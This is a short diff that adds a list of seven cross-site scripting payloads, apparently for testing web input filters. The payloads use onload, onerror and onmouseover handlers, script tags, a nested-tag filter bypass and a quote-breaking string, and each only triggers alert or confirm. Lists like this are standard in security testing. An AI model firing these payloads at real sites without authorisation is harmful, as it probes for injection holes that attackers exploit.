@@ -1,0 +1,7 @@
+<body onload=alert(1)>,
+<script>alert(1)</script>,
+<scr<script>ipt>alert('hello')</script>
+<img src=1 onerror=alert(1)>,
+<svg onload=alert(1)>,
+<x onmouseover=alert(1)>,
+'\'"</Script><Html Onmouseover=(confirm)()//',
